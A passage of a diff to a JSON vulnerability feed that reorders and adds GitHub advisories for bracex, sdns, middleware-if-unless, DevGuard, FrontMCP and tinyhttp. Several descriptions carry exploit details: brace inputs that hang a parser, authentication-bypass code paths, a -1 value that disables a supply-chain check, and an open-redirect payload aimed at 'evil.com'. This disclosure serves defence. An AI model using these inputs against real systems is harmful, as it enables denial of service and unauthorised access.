+        "https://github.com/BackendStack21/middleware-if-unless/commit/a30e9ac85ff0c30f6b470d20ec6fe4a0d03b9c5c",
+        "https://github.com/BackendStack21/middleware-if-unless/releases/tag/v1.6.1",
+        "https://github.com/advisories/GHSA-qh3v-q696-68m4"
+      ],
+      "patchUrls": [
+        "https://github.com/BackendStack21/middleware-if-unless/commit/a30e9ac85ff0c30f6b470d20ec6fe4a0d03b9c5c"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "middleware-if-unless",
+          "ge": "1.6.0",
+          "lt": "1.6.1",
+          "id": "CVE-2026-85710",
+          "ghsaId": "GHSA-qh3v-q696-68m4",
+          "cve": "CVE-2026-85710",
+          "cwe": "CWE-288",
+          "sev": "high",
+          "note": "middleware-if-unless: Route Cache Collision Enables Authentication Middleware Bypass"
+        }
+      ],
+      "kev": false,
+      "epss": 0.011
+    },
+    {
       "id": "CVE-2026-146404",
       "ghsaId": "GHSA-x3f4-v83f-7wp2",
       "cve": "CVE-2026-146404",
@@ -10392,43 +10563,6 @@
       "epss": 0.0107
     },
     {
-      "id": "CVE-2026-63185",
-      "ghsaId": "GHSA-f5rx-pv38-28f9",
-      "cve": "CVE-2026-63185",
-      "cwe": "CWE-400",
-      "sev": "high",
-      "summary": "Bracex: Denial of Service via Exponential-Time Backtracking on Unbalanced Braces",
-      "description": "### Summary\n\n`bracex` expands a brace pattern such as `a{1,2}b` into a list of strings (`['a1b', 'a2b']`). The library provides a `limit` option (default `1000`) that controls expansion, including the documented ability to disable it with `limit=0`.\n\nWhen the parser encounters a `{` that does not form a valid group, it rewinds and re-parses the remainder of the string from the next character. Each additional unmatched `{` doubles the work, so an input that is small relative to common request-size limits causes `bracex.expand` and `bracex.iexpand` to consume CPU time without bound (triggered by inputs of approximately 24 bytes).\n\nThe `limit` value does not prevent this behavior: the output is a single string, so the counter is not incremented during the failing re-parses, and no `limit` value (including `0`) constrains them.\n\nAll released versions up to and including 2.6 are affected. The issue appears to predate the `limit` feature (added in 2.0), and `limit` does not address it. Entry points are `bracex.expand`, `bracex.iexpand`, and the command line `python -m bracex`, which runs with `limit=0`.\n\n### Details\n\nThe library maintains an internal counter (`self.count`) and raises `ExpansionLimitException` when it exceeds `limit`. This counter is the sole mechanism bounding the work performed. It is not an accurate measure of the work a call will use, because it counts only produced output strings, not parse attempts.\n\nWhen the parser encounters a `{` that does not form a valid group, it rewinds and re-parses the remainder of the string from the next character:\n\nhttps://github.com/facelessuser/bracex/blob/6d109c55372f0d5086adb7cf84a951cc06391a69/bracex/__init__.py#L235-L238\n\nEach unmatched `{` triggers the same failing reparse, doubling the work for each additional `{`. For a run of N opening braces, the inner parse routine executes `2^(N-1)` times. The counter is not incremented during this work (the output is a single string), so no `limit` value constrains it. Tested calls:\n\n```python3\nbracex.expand('{' * 20)  # ca. 4 seconds\nbracex.expand('{' * 24)  # ca. 1 minute\nbracex.expand('{' * 40)  # does not return within practical time limits\n```\n\nOther inputs containing literals:\n\n- `'a' + '{'*18`\n- `'{a'*18` (`{a{a{a…`)\n- `'x{'*18+'y'`\n- `'{'*18 + '}'`\n\n### PoC\n\nHere is an attempted to provide unit tests for each aspect in a similar style to the repo's other tests. Every test asserts the secure behavior, so each one should fail on `bracex<=2.6` and pass once re",
-      "publishedAt": "2026-12-11T00:33:22Z",
-      "updatedAt": "2026-12-11T00:33:24Z",
-      "url": "https://github.com/advisories/GHSA-f5rx-pv38-28f9",
-      "references": [
-        "https://github.com/facelessuser/bracex/security/advisories/GHSA-f5rx-pv38-28f9",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-63185",
-        "https://github.com/facelessuser/bracex/commit/bb8a15a9449f119c1b388f8ed2147500b83e3108",
-        "https://github.com/facelessuser/bracex/blob/3.0/docs/src/markdown/about/changelog.md",
-        "https://github.com/advisories/GHSA-f5rx-pv38-28f9"
-      ],
-      "patchUrls": [
-        "https://github.com/facelessuser/bracex/commit/bb8a15a9449f119c1b388f8ed2147500b83e3108"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "bracex",
-          "lt": "3.0",
-          "id": "CVE-2026-63185",
-          "ghsaId": "GHSA-f5rx-pv38-28f9",
-          "cve": "CVE-2026-63185",
-          "cwe": "CWE-400",
-          "sev": "high",
-          "note": "Bracex: Denial of Service via Exponential-Time Backtracking on Unbalanced Braces"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0106
-    },
-    {
       "id": "CVE-2026-81193",
       "ghsaId": "GHSA-374v-j3m9-frpm",
       "cve": "CVE-2026-81193",
@@ -10666,6 +10800,43 @@
       ],
       "kev": false,
       "epss": 0.0106
+    },
+    {
+      "id": "CVE-2026-63185",
+      "ghsaId": "GHSA-f5rx-pv38-28f9",
+      "cve": "CVE-2026-63185",
+      "cwe": "CWE-400",
+      "sev": "high",
+      "summary": "Bracex: Denial of Service via Exponential-Time Backtracking on Unbalanced Braces",
+      "description": "### Summary\n\n`bracex` expands a brace pattern such as `a{1,2}b` into a list of strings (`['a1b', 'a2b']`). The library provides a `limit` option (default `1000`) that controls expansion, including the documented ability to disable it with `limit=0`.\n\nWhen the parser encounters a `{` that does not form a valid group, it rewinds and re-parses the remainder of the string from the next character. Each additional unmatched `{` doubles the work, so an input that is small relative to common request-size limits causes `bracex.expand` and `bracex.iexpand` to consume CPU time without bound (triggered by inputs of approximately 24 bytes).\n\nThe `limit` value does not prevent this behavior: the output is a single string, so the counter is not incremented during the failing re-parses, and no `limit` value (including `0`) constrains them.\n\nAll released versions up to and including 2.6 are affected. The issue appears to predate the `limit` feature (added in 2.0), and `limit` does not address it. Entry points are `bracex.expand`, `bracex.iexpand`, and the command line `python -m bracex`, which runs with `limit=0`.\n\n### Details\n\nThe library maintains an internal counter (`self.count`) and raises `ExpansionLimitException` when it exceeds `limit`. This counter is the sole mechanism bounding the work performed. It is not an accurate measure of the work a call will use, because it counts only produced output strings, not parse attempts.\n\nWhen the parser encounters a `{` that does not form a valid group, it rewinds and re-parses the remainder of the string from the next character:\n\nhttps://github.com/facelessuser/bracex/blob/6d109c55372f0d5086adb7cf84a951cc06391a69/bracex/__init__.py#L235-L238\n\nEach unmatched `{` triggers the same failing reparse, doubling the work for each additional `{`. For a run of N opening braces, the inner parse routine executes `2^(N-1)` times. The counter is not incremented during this work (the output is a single string), so no `limit` value constrains it. Tested calls:\n\n```python3\nbracex.expand('{' * 20)  # ca. 4 seconds\nbracex.expand('{' * 24)  # ca. 1 minute\nbracex.expand('{' * 40)  # does not return within practical time limits\n```\n\nOther inputs containing literals:\n\n- `'a' + '{'*18`\n- `'{a'*18` (`{a{a{a…`)\n- `'x{'*18+'y'`\n- `'{'*18 + '}'`\n\n### PoC\n\nHere is an attempted to provide unit tests for each aspect in a similar style to the repo's other tests. Every test asserts the secure behavior, so each one should fail on `bracex<=2.6` and pass once re",
+      "publishedAt": "2026-12-11T00:33:22Z",
+      "updatedAt": "2026-12-11T00:33:24Z",
+      "url": "https://github.com/advisories/GHSA-f5rx-pv38-28f9",
+      "references": [
+        "https://github.com/facelessuser/bracex/security/advisories/GHSA-f5rx-pv38-28f9",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-63185",
+        "https://github.com/facelessuser/bracex/commit/bb8a15a9449f119c1b388f8ed2147500b83e3108",
+        "https://github.com/facelessuser/bracex/blob/3.0/docs/src/markdown/about/changelog.md",
+        "https://github.com/advisories/GHSA-f5rx-pv38-28f9"
+      ],
+      "patchUrls": [
+        "https://github.com/facelessuser/bracex/commit/bb8a15a9449f119c1b388f8ed2147500b83e3108"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "bracex",
+          "lt": "3.0",
+          "id": "CVE-2026-63185",
+          "ghsaId": "GHSA-f5rx-pv38-28f9",
+          "cve": "CVE-2026-63185",
+          "cwe": "CWE-400",
+          "sev": "high",
+          "note": "Bracex: Denial of Service via Exponential-Time Backtracking on Unbalanced Braces"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0105
     },
     {
       "id": "CVE-2026-145368",
@@ -16265,53 +16436,6 @@
       "epss": 0.0078
     },
     {
-      "id": "CVE-2026-85997",
-      "ghsaId": "GHSA-mqfw-f48p-2vc8",
-      "cve": "CVE-2026-85997",
-      "cwe": "CWE-672",
-      "sev": "high",
-      "summary": "sdns: Ghost-domain attack with prefetch after parent delegation withdrawal",
-      "description": "## Summary\n\nThere appears to be a ghost-domain behavior in SDNS when cache prefetch is enabled.\n\nIn a local Docker lab, after the parent zone had already withdrawn the delegation for `loop.ghostzone.` and was returning `NXDOMAIN` for descendants, SDNS still refreshed the former child-side `NS` RRset from the old child authoritative server and continued returning positive answers below the withdrawn child.\n\nThe key observation is that the refresh/prefetch path did not go back to the parent authority to confirm that `loop.ghostzone.` was still delegated. Instead, SDNS reused the cached nameserver information for `loop.ghostzone.` and sent the refresh query to the former child server.\n\nGenerative AI tools were used for lab automation and report drafting, but the behavior was manually verified in a Docker lab before writing this issue.\n\n## Tested version\n\n```text\nsdns v1.7.2\ngo version: go1.26.5\nplatform: linux/arm64\n```\n\nThe GitHub release/tag checked during the test was:\n\n```text\ntag: v1.7.2\ncommit: 5c33725d7cf8d01a30465fd0db63bf1dbba5f326\nrelease: https://github.com/semihalev/sdns/releases/tag/v1.7.2\n```\n\n## Preconditions and assumptions\n\nThis report is based on a controlled resolver lab, not an Internet-wide claim about all deployments.\n\nThe confirmed reproduction used these conditions:\n\n- SDNS is acting as a recursive resolver with caching enabled.\n- `prefetch` is enabled.\n- DNSSEC validation is disabled for the synthetic test namespace.\n- QNAME minimization is disabled in the lab (`qname_min_level = 0`).\n- The former child authoritative server remains reachable after the parent withdraws the delegation.\n- The former child can delay `NS` responses so that refresh timing crosses the prior lease boundary.\n- The lab uses synthetic root, parent, and child authorities inside one Docker network.\n\nThe attacker model in this lab is not spoofing-only. The attacker controls the former child authoritative server and can cause/observe recursive queries. The parent withdrawal behavior is simulated by the lab parent authority.\n\n## Impact\n\nThe impact is namespace inconsistency after delegation withdrawal:\n\n- The parent zone has withdrawn the child delegation.\n- The parent returns `NXDOMAIN` for names below the removed child.\n- SDNS continues to return positive answers below the removed child.\n- SDNS refreshes the old `loop.ghostzone. NS` RRset from the former child authority.\n\nIn the verified run:\n\n```json\n{\n  \"sdns_version\": \"sdns v1.7.2\\ngo version: go1.26.5\\nplatform",
-      "publishedAt": "2026-12-11T17:54:42Z",
-      "updatedAt": "2026-12-11T17:54:46Z",
-      "url": "https://github.com/advisories/GHSA-mqfw-f48p-2vc8",
-      "references": [
-        "https://github.com/semihalev/sdns/security/advisories/GHSA-mqfw-f48p-2vc8",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-85997",
-        "https://github.com/semihalev/sdns/pull/513",
-        "https://github.com/semihalev/sdns/pull/514",
-        "https://github.com/semihalev/sdns/pull/515",
-        "https://github.com/semihalev/sdns/commit/39825c74fbbc978d626fff340c949d1dcd7c7e16",
-        "https://github.com/semihalev/sdns/commit/a799a5972c5f3a6696554192e1664846b16d9bc9",
-        "https://github.com/semihalev/sdns/commit/f0e26da59a8f65d25170706792016b9c771a1a51",
-        "https://github.com/semihalev/sdns/releases/tag/v1.7.3",
-        "https://github.com/advisories/GHSA-mqfw-f48p-2vc8"
-      ],
-      "patchUrls": [
-        "https://github.com/semihalev/sdns/pull/513",
-        "https://github.com/semihalev/sdns/pull/514",
-        "https://github.com/semihalev/sdns/pull/515",
-        "https://github.com/semihalev/sdns/commit/39825c74fbbc978d626fff340c949d1dcd7c7e16",
-        "https://github.com/semihalev/sdns/commit/a799a5972c5f3a6696554192e1664846b16d9bc9",
-        "https://github.com/semihalev/sdns/commit/f0e26da59a8f65d25170706792016b9c771a1a51"
-      ],
-      "packages": [
-        {
-          "ecosystem": "go",
-          "name": "github.com/semihalev/sdns",
-          "lt": "1.7.3",
-          "id": "CVE-2026-85997",
-          "ghsaId": "GHSA-mqfw-f48p-2vc8",
-          "cve": "CVE-2026-85997",
-          "cwe": "CWE-672",
-          "sev": "high",
-          "note": "sdns: Ghost-domain attack with prefetch after parent delegation withdrawal"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0077
-    },
-    {
       "id": "CVE-2026-142597",
       "ghsaId": "GHSA-5554-xpxf-j3jr",
       "cve": "CVE-2026-142597",
@@ -17991,6 +18115,45 @@
       "epss": 0.0073
     },
     {
+      "id": "CVE-2026-77527",
+      "ghsaId": "GHSA-479r-gv45-rqj9",
+      "cve": "CVE-2026-77527",
+      "cwe": "CWE-20",
+      "sev": "medium",
+      "summary": "DevGuard: Missing server-side validation of dependency-proxy \"Minimum release age\" allows silently disabling the cooldown supply-chain protection",
+      "description": "### Impact\n\nThe “Minimum release age” (cooldown period) of the dependency proxy / dependency firewall\nis a supply-chain protection: it blocks package versions that were published more recently\nthan the configured number of hours, mitigating attacks that rely on freshly published\nmalicious package versions. The value is range-checked only in the UI (`min={0}`) and is\nnot validated server-side.\n\nAs a result, a value of `-1` (or `0`) submitted via the API is accepted, stored, and\ndisplayed as the \"Minimum release age\", but **causes every cooldown check to be skipped**,\nsilently nullifying the protection.\n\n**Who is impacted:** DevGuard deployments that rely on the dependency proxy's\n\"Minimum release age\" cooldown as a supply-chain defense.\n\n### Preconditions\n\n- An authenticated account permitted to update the dependency-proxy configuration for the\n  target organization/project/asset.\n\n### Patches\n\nhttps://github.com/l3montree-dev/devguard/commit/020a8ec293188161e00bb6fa2b99ecd83cb39dde\n\n### Workarounds\n\nNone.\n\n### Related\n\n- Affected source:\n  - `controllers/dependencyfirewall/controller.go:78-81` (`MinReleaseAge int`, no range)\n  - `controllers/dependencyfirewall/controller.go:312-319` (`LoadConfigs`, no bounds check)\n  - Enforcement gated on `> 0`: `controllers/dependencyfirewall/golang.go:185,227,303`,\n    `npm.go:169,210,311`, `python.go:178`\n    \n### Credit\n\nA huge thank you to [Laokoon Security](https://laokoon-security.com/) for finding and responsibly reporting this vulnerability as part of a joint penetration test!",
+      "publishedAt": "2026-12-11T22:27:05Z",
+      "updatedAt": "2026-12-11T22:27:07Z",
+      "url": "https://github.com/advisories/GHSA-479r-gv45-rqj9",
+      "references": [
+        "https://github.com/l3montree-dev/devguard/security/advisories/GHSA-479r-gv45-rqj9",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-77527",
+        "https://github.com/l3montree-dev/devguard/pull/2457",
+        "https://github.com/l3montree-dev/devguard/commit/020a8ec293188161e00bb6fa2b99ecd83cb39dde",
+        "https://github.com/l3montree-dev/devguard/releases/tag/v1.9.1",
+        "https://github.com/advisories/GHSA-479r-gv45-rqj9"
+      ],
+      "patchUrls": [
+        "https://github.com/l3montree-dev/devguard/pull/2457",
+        "https://github.com/l3montree-dev/devguard/commit/020a8ec293188161e00bb6fa2b99ecd83cb39dde"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/l3montree-dev/devguard",
+          "lt": "1.9.1",
+          "id": "CVE-2026-77527",
+          "ghsaId": "GHSA-479r-gv45-rqj9",
+          "cve": "CVE-2026-77527",
+          "cwe": "CWE-20",
+          "sev": "medium",
+          "note": "DevGuard: Missing server-side validation of dependency-proxy \"Minimum release age\" allows silently disabling the cooldown supply-chain protection"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0072
+    },
+    {
       "id": "CVE-2026-126195",
       "ghsaId": "GHSA-3pfc-79r8-p8r7",
       "cve": "CVE-2026-126195",
@@ -18408,44 +18571,6 @@
       ],
       "kev": false,
       "epss": 0.0071
-    },
-    {
-      "id": "CVE-2026-85710",
-      "ghsaId": "GHSA-qh3v-q696-68m4",
-      "cve": "CVE-2026-85710",
-      "cwe": "CWE-288",
-      "sev": "high",
-      "summary": "middleware-if-unless: Route Cache Collision Enables Authentication Middleware Bypass",
-      "description": "### Summary\n\nThe `fastHashEndpoints()` function in `middleware-if-unless` v1.6.0 (`index.js:20–34`) computes router cache keys using only the endpoint array's length, first element, and last element. Two arrays that share the same length, first, and last endpoints but differ in any middle element produce an identical cache key. When a consuming application calls `auth.unless()` twice under the same factory instance with such colliding arrays, the second call retrieves the stale router built for the first call. In the `unless` mode this causes the middleware wrapper to invoke `next()` instead of the protected middleware for routes that should be guarded, achieving a full authentication bypass over the network without any credentials.\n\n### Details\n\n**Vulnerable function — `index.js:20–34`**\n\n```js\nfunction fastHashEndpoints (endpoints) {\n  if (!Array.isArray(endpoints) || endpoints.length === 0) return ''\n\n  let hash = endpoints.length.toString()\n  const first = endpoints[0]\n  const last = endpoints[endpoints.length - 1]\n\n  hash += '|' + (typeof first === 'string' ? first : (first.url || '') + (first.methods ? first.methods.join(',') : ''))\n  hash += '|' + (typeof last === 'string' ? last : (last.url || '') + (last.methods ? last.methods.join(',') : ''))\n\n  return hash\n}\n```\n\nThe function produces the string `\"3|/health|/status\"` for both `['/health', '/admin', '/status']` and `['/health', '/public', '/status']`, colliding on the middle element.\n\n**Cache lookup and stale router reuse — `index.js:91–92` and `index.js:112`**\n\n```js\nconst cacheKey = fastHashEndpoints(endpoints)\nrouter = cache.get(cacheKey)          // returns stale router on collision\n// ...\ncache.set(cacheKey, router)           // overwrites with stale value; second caller never builds its own router\n```\n\n**Route evaluation against the wrong router — `index.js:132`**\n\n```js\nshouldExecute = router.lookup(req, res)\n```\n\nWhen the cache key collides, `router` was built for the first endpoint array (which listed `/admin` as an exclusion). `router.lookup()` therefore returns a positive match for `GET /admin`, making `shouldExecute = true`.\n\n**Authentication middleware bypass — `index.js:137–141`**\n\n```js\nif ((isIff && shouldExecute) || (!isIff && !shouldExecute)) {\n  return middleware(req, res, next)\n}\nreturn next()     // <- reached for /admin in the second unless() context\n```\n\nBecause `!isIff` (unless mode) and `!shouldExecute` is `false` (stale match is true), the branch resolves to `next()`, sk",
-      "publishedAt": "2026-12-11T17:59:31Z",
-      "updatedAt": "2026-12-11T17:59:36Z",
-      "url": "https://github.com/advisories/GHSA-qh3v-q696-68m4",
-      "references": [
-        "https://github.com/BackendStack21/middleware-if-unless/security/advisories/GHSA-qh3v-q696-68m4",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-85710",
-        "https://github.com/BackendStack21/middleware-if-unless/commit/a30e9ac85ff0c30f6b470d20ec6fe4a0d03b9c5c",
-        "https://github.com/BackendStack21/middleware-if-unless/releases/tag/v1.6.1",
-        "https://github.com/advisories/GHSA-qh3v-q696-68m4"
-      ],
-      "patchUrls": [
-        "https://github.com/BackendStack21/middleware-if-unless/commit/a30e9ac85ff0c30f6b470d20ec6fe4a0d03b9c5c"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "middleware-if-unless",
-          "ge": "1.6.0",
-          "lt": "1.6.1",
-          "id": "CVE-2026-85710",
-          "ghsaId": "GHSA-qh3v-q696-68m4",
-          "cve": "CVE-2026-85710",
-          "cwe": "CWE-288",
-          "sev": "high",
-          "note": "middleware-if-unless: Route Cache Collision Enables Authentication Middleware Bypass"
-        }
-      ],
-      "kev": false,
-      "epss": 0.007
     },
     {
       "id": "CVE-2026-120701",
@@ -19607,39 +19732,50 @@
       "epss": 0.0068
     },
     {
-      "id": "CVE-2026-77527",
-      "ghsaId": "GHSA-479r-gv45-rqj9",
-      "cve": "CVE-2026-77527",
-      "cwe": "CWE-20",
-      "sev": "medium",
-      "summary": "DevGuard: Missing server-side validation of dependency-proxy \"Minimum release age\" allows silently disabling the cooldown supply-chain protection",
-      "description": "### Impact\n\nThe “Minimum release age” (cooldown period) of the dependency proxy / dependency firewall\nis a supply-chain protection: it blocks package versions that were published more recently\nthan the configured number of hours, mitigating attacks that rely on freshly published\nmalicious package versions. The value is range-checked only in the UI (`min={0}`) and is\nnot validated server-side.\n\nAs a result, a value of `-1` (or `0`) submitted via the API is accepted, stored, and\ndisplayed as the \"Minimum release age\", but **causes every cooldown check to be skipped**,\nsilently nullifying the protection.\n\n**Who is impacted:** DevGuard deployments that rely on the dependency proxy's\n\"Minimum release age\" cooldown as a supply-chain defense.\n\n### Preconditions\n\n- An authenticated account permitted to update the dependency-proxy configuration for the\n  target organization/project/asset.\n\n### Patches\n\nhttps://github.com/l3montree-dev/devguard/commit/020a8ec293188161e00bb6fa2b99ecd83cb39dde\n\n### Workarounds\n\nNone.\n\n### Related\n\n- Affected source:\n  - `controllers/dependencyfirewall/controller.go:78-81` (`MinReleaseAge int`, no range)\n  - `controllers/dependencyfirewall/controller.go:312-319` (`LoadConfigs`, no bounds check)\n  - Enforcement gated on `> 0`: `controllers/dependencyfirewall/golang.go:185,227,303`,\n    `npm.go:169,210,311`, `python.go:178`\n    \n### Credit\n\nA huge thank you to [Laokoon Security](https://laokoon-security.com/) for finding and responsibly reporting this vulnerability as part of a joint penetration test!",
-      "publishedAt": "2026-12-11T22:27:05Z",
-      "updatedAt": "2026-12-11T22:27:07Z",
-      "url": "https://github.com/advisories/GHSA-479r-gv45-rqj9",
+      "id": "CVE-2026-67532",
+      "ghsaId": "GHSA-hvvp-67p3-j379",
+      "cve": "CVE-2026-67532",
+      "cwe": "CWE-287",
+      "sev": "high",
+      "summary": "FrontMCP: Transparent JWT Issuer and Audience Validation Bypass in `@frontmcp/auth` and `@frontmcp/sdk`",
+      "description": "### Summary\n\n`verifyTransparentToken()` in `@frontmcp/auth` v1.4.0 extracts the `iss` claim from the unverified JWT payload and appends it to the issuer allowlist passed to `jose`'s `jwtVerify`. This makes the issuer check a tautology — a token's own claimed issuer is always accepted — allowing any token signed by a configured JWKS key to authenticate regardless of its actual issuer. Additionally, the `session:verify` flow in `@frontmcp/sdk` performs no `aud` claim validation after a successful transparent-mode verification, enabling cross-service token reuse. Both flaws are remotely exploitable by a low-privileged attacker and together allow complete authentication bypass on any MCP/HTTP route protected by transparent auth mode.\n\n### Details\n\n**Flaw 1 — Issuer validation bypass (`libs/auth/src/jwks/jwks.service.ts:112–118`)**\n\n`verifyTransparentToken()` decodes the JWT payload *before* any cryptographic verification and adds the decoded `iss` claim to the `issuer` array supplied to `jwtVerify`:\n\n```ts\n// libs/auth/src/jwks/jwks.service.ts:112-118\nconst draftPayload = decodeJwtPayloadSafe(token);\nconst JWKS = createLocalJWKSet(jwks);\nconst { payload, protectedHeader } = await jwtVerify(token, JWKS, {\n  issuer: [normalizeIssuer(p.issuerUrl)].concat(\n    (draftPayload?.['iss'] ? [draftPayload['iss']] : []) as string[],\n  ),\n});\n```\n\nBecause `token.iss` is always in the set `{configuredIssuer, token.iss}`, the issuer constraint is trivially satisfied for any token that passes signature verification. An attacker who holds a JWT signed by the JWKS key (e.g. a legitimate token issued to them by the same IdP for a different service) can set an arbitrary `iss` value and have it accepted by the victim service.\n\n**Flaw 2 — Missing audience validation (`libs/sdk/src/auth/flows/session.verify.flow.ts:414–443`)**\n\nAfter `verifyTransparentToken()` returns `ok: true`, the `session:verify` flow only checks the `scope` claim; the `aud` claim is never validated:\n\n```ts\n// libs/sdk/src/auth/flows/session.verify.flow.ts:414-443\nif (result.ok) {\n  this.state.set({ jwtPayload: result.payload });\n  // Check required scopes (RFC 6750 §3.1) ...\n  ...\n  return;\n}\n```\n\nThis means a legitimate token issued for service A (audience `https://service-a.example`) is accepted unchanged by service B.\n\n**Taint data-flow path:**\n\n1. `libs/sdk/src/scope/flows/http.request.flow.ts:209` — HTTP request enters auth gate via `scope.runFlow('session:verify', { request })`.\n2. `libs/sdk/src/auth/flow",
+      "publishedAt": "2026-12-11T17:53:21Z",
+      "updatedAt": "2026-12-11T17:53:24Z",
+      "url": "https://github.com/advisories/GHSA-hvvp-67p3-j379",
       "references": [
-        "https://github.com/l3montree-dev/devguard/security/advisories/GHSA-479r-gv45-rqj9",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-77527",
-        "https://github.com/l3montree-dev/devguard/pull/2457",
-        "https://github.com/l3montree-dev/devguard/commit/020a8ec293188161e00bb6fa2b99ecd83cb39dde",
-        "https://github.com/l3montree-dev/devguard/releases/tag/v1.9.1",
-        "https://github.com/advisories/GHSA-479r-gv45-rqj9"
+        "https://github.com/agentfront/frontmcp/security/advisories/GHSA-hvvp-67p3-j379",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-67532",
+        "https://github.com/agentfront/frontmcp/pull/502",
+        "https://github.com/agentfront/frontmcp/commit/f741765e56000214772fe7a657332b8ee6f8a7b6",
+        "https://github.com/agentfront/frontmcp/releases/tag/v1.5.4",
+        "https://github.com/advisories/GHSA-hvvp-67p3-j379"
       ],
       "patchUrls": [
-        "https://github.com/l3montree-dev/devguard/pull/2457",
-        "https://github.com/l3montree-dev/devguard/commit/020a8ec293188161e00bb6fa2b99ecd83cb39dde"
+        "https://github.com/agentfront/frontmcp/pull/502",
+        "https://github.com/agentfront/frontmcp/commit/f741765e56000214772fe7a657332b8ee6f8a7b6"
       ],
       "packages": [
         {
-          "ecosystem": "go",
-          "name": "github.com/l3montree-dev/devguard",
-          "lt": "1.9.1",
-          "id": "CVE-2026-77527",
-          "ghsaId": "GHSA-479r-gv45-rqj9",
-          "cve": "CVE-2026-77527",
-          "cwe": "CWE-20",
-          "sev": "medium",
-          "note": "DevGuard: Missing server-side validation of dependency-proxy \"Minimum release age\" allows silently disabling the cooldown supply-chain protection"
+          "ecosystem": "npm",
+          "name": "@frontmcp/auth",
+          "lt": "1.5.4",
+          "id": "CVE-2026-67532",
+          "ghsaId": "GHSA-hvvp-67p3-j379",
+          "cve": "CVE-2026-67532",
+          "cwe": "CWE-287",
+          "sev": "high",
+          "note": "FrontMCP: Transparent JWT Issuer and Audience Validation Bypass in `@frontmcp/auth` and `@frontmcp/sdk`"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "@frontmcp/sdk",
+          "lt": "1.5.4",
+          "id": "CVE-2026-67532",
+          "ghsaId": "GHSA-hvvp-67p3-j379",
+          "cve": "CVE-2026-67532",
+          "cwe": "CWE-287",
+          "sev": "high",
+          "note": "FrontMCP: Transparent JWT Issuer and Audience Validation Bypass in `@frontmcp/auth` and `@frontmcp/sdk`"
         }
       ],
       "kev": false,
@@ -19962,6 +20098,46 @@
       ],
       "kev": false,
       "epss": 0.0068
+    },
+    {
+      "id": "CVE-2026-85989",
+      "ghsaId": "GHSA-8q4p-mhxr-fq83",
+      "cve": "CVE-2026-85989",
+      "cwe": "CWE-20",
+      "sev": "medium",
+      "summary": "tinyhttp: Open Redirect via Backslash Preservation in @tinyhttp/res",
+      "description": "### Summary\n_A vulnerability exists in the `@tinyhttp/res` package where the `setLocationHeader` function fails to properly encode or reject backslash (`\\`) characters in the authority portion of a URL. This can lead to an Open Redirect when user-controlled input is passed to `res.redirect()` or `res.location()`._\n\nThis behavior is a discrepancy from Express.js v5, which mitigates this by using the `encodeurl` library to properly encode dangerous characters in the entire URL. Tinyhttp's custom implementation in `packages/res/src/headers.ts` explicitly allows backslashes in the regex match and only encodes the path portion, leaving the authority vulnerable.\n\n### Details\nAffected file(s): `packages/res/src/header.ts`\nFunction: `setLocationHeader`\nLine: 36 - 51\nRegex: schemeAndHostRegExp\n\nSnippet:\n```\nconst charsetRegExp = /;\\s*charset\\s*=/\nconst schemeAndHostRegExp = /^(?:[a-zA-Z][a-zA-Z0-9+.-]*:)?\\/\\/[^\\\\/?#]+/\n```\n\nAnalysis:\n`setLocationHeader` uses regex to match the scheme + host portion of the URL and only decodes the portion _**after**_ the match\n\nThe regex used in `schemeAndHostRegExp` is defined as:\n`/^(?:[a-zA-Z][a-zA-Z0-9+.-]*:)?\\/\\/[^\\\\/?#]+/`\n\nwhere the part `[^\\\\/?#]` _**explicitly allow backslashes**_ in the authority.\n\nwhen an URL like `http://evil.com\\@trusted.com` is processed the backslash is preserved in raw form in the HTTP `Location` header.\n\nwhile most modern browsers seems to handle this differently, there exists some unpredictable outcome especially from the legacy or older browser or parsing implementation that a backslash (`\\`) in the authority portion of an URL is treated the similarly to a forward slash (`/').\n\nas for the example `http://evil.com\\@trusted.com` some older browser or certain parsing implementation may interpret the authority as just `evil.com`, ignoring everything after the backslash,  or treating the entire segment `evil.com\\@trusted.com` as an userinfo. Either case, the redirect may land on `evil.com`.\n\n### PoC\n#### Prequisite (used during testing):\n- Node.js >= 16.10.0\n- `tsx` or `ts-node`\n\n#### PoC Server (server.ts)\n```\nimport { App } from '@tinyhttp/app'                                                                               \n                                                                                                                      \n    const app = new App()                                                                                             \n                                             ",
+      "publishedAt": "2026-12-11T00:38:47Z",
+      "updatedAt": "2026-12-11T00:38:52Z",
+      "url": "https://github.com/advisories/GHSA-8q4p-mhxr-fq83",
+      "references": [
+        "https://github.com/tinyhttp/tinyhttp/security/advisories/GHSA-8q4p-mhxr-fq83",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-85989",
+        "https://github.com/tinyhttp/tinyhttp/pull/514",
+        "https://github.com/tinyhttp/tinyhttp/commit/4869a413e4c0b3adb9ff5cb68dedeb45f282cd1a",
+        "https://github.com/tinyhttp/tinyhttp/releases/tag/@tinyhttp/res@2.2.13",
+        "https://github.com/advisories/GHSA-8q4p-mhxr-fq83"
+      ],
+      "patchUrls": [
+        "https://github.com/tinyhttp/tinyhttp/pull/514",
+        "https://github.com/tinyhttp/tinyhttp/commit/4869a413e4c0b3adb9ff5cb68dedeb45f282cd1a"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "@tinyhttp/res",
+          "ge": "2.2.11",
+          "lt": "2.2.13",
+          "id": "CVE-2026-85989",
+          "ghsaId": "GHSA-8q4p-mhxr-fq83",
+          "cve": "CVE-2026-85989",
+          "cwe": "CWE-20",
+          "sev": "medium",
+          "note": "tinyhttp: Open Redirect via Backslash Preservation in @tinyhttp/res"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0067
     },
     {
       "id": "CVE-2026-140252",
@@ -24073,46 +24249,6 @@
